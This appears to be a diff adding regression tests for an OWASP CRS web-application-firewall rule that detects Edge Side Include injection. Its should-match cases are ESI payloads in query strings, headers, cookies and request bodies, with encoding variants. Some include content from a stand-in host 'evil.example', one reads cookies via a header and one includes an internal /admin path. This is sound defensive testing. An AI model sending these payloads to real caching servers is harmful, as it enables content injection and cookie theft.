@@ -1,0 +1,467 @@
+---
+meta:
+  author: "etiennemunnich"
+rule_id: 934230
+tests:
+  - test_id: 1
+    desc: "ESI include with src in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cesi%3Ainclude%20src%3D%22http%3A%2F%2Fevil.example%2Fx%22%2F%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 2
+    desc: "ESI debug element in a query argument (no src, not caught by XSS rules) (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cesi%3Adebug%2F%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 3
+    desc: "ESI closing tag in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3C%2Fesi%3Aremove%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 4
+    desc: "ESI choose/when without variables in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cesi%3Achoose%3E%3Cesi%3Awhen%20test%3D%221%3D%3D1%22%3Ea%3C%2Fesi%3Awhen%3E%3C%2Fesi%3Achoose%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 5
+    desc: "ESI comment form in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=a%3C%21--esi--%3Eb"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 6
+    desc: "ESI element in upper case in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3CESI%3ADEBUG%2F%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 7
+    desc: "ESI element HTML-entity encoded in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%26lt%3Besi%3Adebug%2F%26gt%3B"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 8
+    desc: "ESI element double URL encoded in a query argument (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%253Cesi%253Adebug%252F%253E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 9
+    desc: "ESI element as an argument name (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?%3Cesi%3Adebug%2F%3E=1"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 10
+    desc: "ESI include in the X-Forwarded-Host header (reflected, unkeyed header) (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            X-Forwarded-Host: "<esi:include src=\"http://evil.example/x\"/>"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 11
+    desc: "ESI debug element in the X-Forwarded-Host header (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            X-Forwarded-Host: "<esi:debug/>"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 12
+    desc: "ESI debug element in the User-Agent header (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "<esi:debug/>"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 13
+    desc: "ESI comment form with cookie variable in the Referer header (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Referer: "<!--esi $(HTTP_COOKIE) -->"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 14
+    desc: "ESI include in the Accept-Language header (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Accept-Language: "<esi:include src=\"/admin\"/>"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 15
+    desc: "ESI debug element in a cookie value (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Cookie: "pref=%3Cesi%3Adebug%2F%3E"
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 16
+    desc: "ESI element in the request path (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get/%3Cesi:debug%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 17
+    desc: "ESI debug element in a JSON body (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Content-Type: "application/json"
+          method: POST
+          port: 80
+          uri: "/post"
+          version: "HTTP/1.1"
+          data: "{\"x\": \"<esi:debug/>\"}"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 18
+    desc: "ESI assign element in a form body (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Content-Type: "application/x-www-form-urlencoded"
+          method: POST
+          port: 80
+          uri: "/post"
+          version: "HTTP/1.1"
+          data: "x=%3Cesi%3Aassign%20name%3D%22a%22%20value%3D%22b%22%2F%3E"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 19
+    desc: "ESI element in an XML attribute value (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Content-Type: "text/xml"
+          method: POST
+          port: 80
+          uri: "/post"
+          version: "HTTP/1.1"
+          data: "<?xml version=\"1.0\"?><r a=\"&lt;esi:debug/&gt;\">x</r>"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 20
+    desc: "ESI remove block closing a CDATA section in a query argument (Symfony CVE-2026-149617) (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cesi%3Aremove%3E%5D%5D%3E%3C%2Fesi%3Aremove%3E%3Cb%3Ex%3C%2Fb%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 21
+    desc: "ESI remove block with JSON unicode escapes in a JSON body (Symfony CVE-2026-149617) (should match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Content-Type: "application/json"
+          method: POST
+          port: 80
+          uri: "/post"
+          version: "HTTP/1.1"
+          data: "{\"email\":\"\\u003cesi:remove\\u003e]]\\u003e\\u003c/esi:remove\\u003e\"}"
+        output:
+          log:
+            expect_ids: [934230]
+  - test_id: 22
+    desc: "Plain text naming ESI elements without markup (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=Varnish%20supports%20esi%3Ainclude%20and%20esi%3Aremove"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 23
+    desc: "CDN Surrogate-Capability request header (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+            Surrogate-Capability: "abc=\"ESI/1.0\""
+          method: GET
+          port: 80
+          uri: "/get"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 24
+    desc: "HTML comment that starts with esi after a space (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3C%21--%20esi%20fragment%20start%20--%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 25
+    desc: "Element in a namespace that starts with esi (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cesim%3Aitem%3E1%3C%2Fesim%3Aitem%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 26
+    desc: "ESI variable syntax without markup (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%24%28HTTP_HOST%29"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 27
+    desc: "Ordinary HTML in a query argument (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=%3Cb%3Ebold%3C%2Fb%3E%20and%20%3Ci%3Eitalic%3C%2Fi%3E"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
+  - test_id: 28
+    desc: "Thesis title with a colon (should not match)"
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            Accept: "*/*"
+            Host: "localhost"
+            User-Agent: "OWASP CRS test agent"
+          method: GET
+          port: 80
+          uri: "/get?x=Genesis%3A%20thesis%20outline"
+          version: "HTTP/1.1"
+        output:
+          log:
+            no_expect_ids: [934230]
